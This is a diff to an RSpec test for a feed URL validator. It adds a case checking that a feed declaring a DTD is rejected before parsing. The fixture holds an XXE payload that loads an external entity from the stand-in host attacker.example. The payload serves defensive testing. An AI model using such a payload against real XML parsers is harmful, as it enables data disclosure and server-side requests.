@@ -57,6 +57,19 @@ RSpec.describe Feeds::ValidateUrl, :vcr, type: :service do
     expect(described_class.call(valid_feed_url)).to be(true)
   end
 
+  it "returns false for a feed that declares a DTD" do
+    xxe_feed = <<~XML
+      <?xml version="1.0"?>
+      <!DOCTYPE rss [<!ENTITY % remote SYSTEM "http://attacker.example/evil.dtd"> %remote;]>
+      <rss version="2.0"><channel><title>t</title><item><title>i</title></item></channel></rss>
+    XML
+    stub_request(:get, test_url).to_return(status: 200, body: xxe_feed)
+    allow(Feedjira).to receive(:parse).and_call_original
+
+    expect(described_class.call(test_url)).to be(false)
+    expect(Feedjira).not_to have_received(:parse)
+  end
+
   describe "HTTP error status handling across locales" do
     %i[en fr pt].each do |locale|
       context "with #{locale} locale" do
